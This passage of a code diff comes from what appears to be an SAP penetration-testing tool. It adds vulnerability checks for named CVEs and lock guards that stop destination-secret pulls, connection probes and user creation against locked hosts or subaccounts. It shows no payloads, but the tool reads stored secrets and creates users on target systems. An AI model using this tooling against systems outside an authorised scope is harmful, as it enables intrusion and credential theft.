+                        print(f"[*] {node.sid}: check_cve_2025_42884")
+                        sapmap_scanner.check_cve_2025_42884(node)
+                    except Exception as e:
+                        print(f"[-] {node.sid}: check_cve_42884 failed: {e}")
                     if sapmap_stop.is_stop_requested():
                         print(f"[!] STOP — vuln sweep aborted")
                         return
@@ -21183,13 +22257,20 @@ def create_app(api: SAPMAPApi) -> Bottle:
                 if n.ms_vulnerable: hits.append("10KBlaze")
                 if getattr(n, "cve_2025_31324_vulnerable", False):
                     hits.append("CVE-2025-31324")
+                if getattr(n, "cve_2025_42884_vulnerable", False):
+                    hits.append("CVE-2025-42884")
                 if getattr(n, "cve_2020_6287_vulnerable", False):
                     hits.append("RECON")
                 if getattr(n, "cve_2022_22536_vulnerable", False):
                     hits.append("ICMAD")
+                if getattr(n, "cve_2026_58240_vulnerable", False):
+                    hits.append("CVE-2026-58240")
                 if (getattr(n, "saprouter_info", None)
                         and n.saprouter_info.get("vulnerable")):
                     hits.append("Router-InfoLeak")
+                if (getattr(n, "ms_info_leak", None)
+                        and n.ms_info_leak.get("vulnerable")):
+                    hits.append("MS-InfoLeak")
                 if n.sid in default_creds_hits:
                     hits.append("DefaultCreds")
                 if hits:
@@ -22033,6 +23114,19 @@ def create_app(api: SAPMAPApi) -> Bottle:
         if not token:
             return json.dumps({"ok": False,
                                "error": f"No token stored for region {region!r}"})
+        # Issue #85 — the destination-service token carries its bound
+        # subaccount UUID in the ext_attr.subaccountid claim; resolve it
+        # OFFLINE (no network) so a locked subaccount is refused BEFORE any
+        # region-API contact.  A subaccount never seen can't be locked, so a
+        # first-time pull is unaffected.
+        _pre_uuid = extract_subaccount_id_from_destination_token(
+            decode_token_claims(token))
+        if _pre_uuid and _lock.is_btp_subaccount_locked(api.state, _pre_uuid):
+            response.status = 423
+            _console_lock_blocked(f"BTP:{_pre_uuid[:8]}", "pull destinations")
+            return json.dumps({"ok": False, "error": "host_locked",
+                               "message": "BTP subaccount is LOCKED — unlock it "
+                                          "with a recorded reason to re-arm."})
         try:
             dests, err, sub_uuid = pull_destinations_via_destination_token(
                 token, region)
@@ -22276,6 +23370,16 @@ def create_app(api: SAPMAPApi) -> Bottle:
             return json.dumps({"ok": False,
                                "error": f"Unknown BTP subaccount {uuid!r}.  "
                                          "Run /api/btp/enumerate first."})
+        # Issue #85 — a locked subaccount is excluded from further automated
+        # contact; the destination pull reads its secrets, so refuse it (the
+        # subaccount stays visible on the map).
+        if _lock.is_btp_subaccount_locked(api.state, uuid):
+            response.status = 423
+            _console_lock_blocked(f"BTP:{(uuid or '')[:8]}",
+                                  "pull destinations")
+            return json.dumps({"ok": False, "error": "host_locked",
+                               "message": "BTP subaccount is LOCKED — unlock it "
+                                          "with a recorded reason to re-arm."})
         token = api.btp_tokens.get(sub.region) or ""
         if not token:
             return json.dumps({"ok": False,
@@ -22380,6 +23484,43 @@ def create_app(api: SAPMAPApi) -> Bottle:
         pwd = conn.secstore_password or ""
         target = (api.state.get_node(conn.target_sid)
                   if conn.target_sid else None)
+        # Issue #85 — connection-keyed lock guard.  This body runs for BOTH
+        # the /api/btp/test_destination route AND the cert-auth-mint
+        # auto-sweep; neither is a <sid> route the HTTP gate can key on, so
+        # the guard lives here (the one contact chokepoint).  Refuse the probe
+        # when the mapped target node is on a locked host, or — for an
+        # unmapped / HTTP-only destination — when the destination URL host
+        # itself is locked.  Fail-safe: block if EITHER identity is locked.
+        _blocked_host = ""
+        if target is not None and _lock.is_locked(api.state, target):
+            _blocked_host = (_lock.locked_record_for(api.state, target)
+                             or {}).get("host") or (conn.target_sid or "?")
+        elif conn.http_url:
+            from urllib.parse import urlparse as _urlparse
+            # http_url is self-reported destination data (attacker-influenced,
+            # like the hostname _console_lock_blocked escapes).  A malformed
+            # value — e.g. a bad IPv6 literal 'http://[::1' — makes urlparse /
+            # .hostname raise ValueError; left unhandled it would kill this
+            # _bg thread (its wrapper has no except), leave conn.tested False
+            # and hang the modal poller.  Treat an unparseable URL as "no host
+            # to match" and fall through: we can't prove it's locked, and the
+            # downstream HTTP probe fails on the same URL anyway — no contact
+            # to a locked host slips past.
+            try:
+                _uh = (_urlparse(conn.http_url).hostname or "")
+            except ValueError:
+                _uh = ""
+            if _uh and _lock.is_host_locked(api.state, _uh):
+                _blocked_host = _uh
+        if _blocked_host:
+            conn.tested = True
+            conn.check_error = ("target host is LOCKED — unlock it with a "
+                                "recorded reason to re-arm live testing")
+            _console_lock_blocked(_blocked_host,
+                                  f"BTP test {source_sid}→{dest_name}")
+            print(f"[!] BTP test {source_sid}→{dest_name}: target host "
+                  f"{_blocked_host} is LOCKED (#85) — probe skipped")
+            return
         is_rfc = (conn.conn_type or "").lower() == "rfc"
         print(f"[*] BTP test: {source_sid} → {dest_name} "
               f"(type={conn.conn_type or 'rfc'}, "
@@ -22630,6 +23771,26 @@ def create_app(api: SAPMAPApi) -> Bottle:
             return json.dumps({"error":
                 f"connection {source_sid} → {dest_name} → "
                 f"{target_sid} not found"})
+        # Issue #85 — body-keyed target.  propagate_from_node already refuses
+        # a locked target in-process (returns no users), but that is silent
+        # and still spins up a background task; resolve the body's target_sid
+        # here so the operator gets the same 423 + console feedback the HTTP
+        # gate gives a path-keyed <sid> route.
+        _tnode = api.state.get_node(target_sid)
+        if _tnode is not None and _lock.is_locked(api.state, _tnode):
+            _rec = _lock.locked_record_for(api.state, _tnode) or {}
+            _console_lock_blocked(_rec.get("host") or target_sid,
+                                  f"BTP create user {source_sid}→"
+                                  f"{target_sid}")
+            response.status = "423 Locked"
+            return json.dumps({
+                "error": "host_locked",
+                "message": ("Target host is LOCKED and excluded from further "
+                            "automated contact.  Unlock it with a recorded "
+                            "reason to re-arm live testing."),
+                "host": _rec.get("host", ""),
+                "reason": _rec.get("reason", ""),
+            })
         if not conn.logon_successful:
             return json.dumps({"error":
                 "Run Test Connection first — propagation requires a "
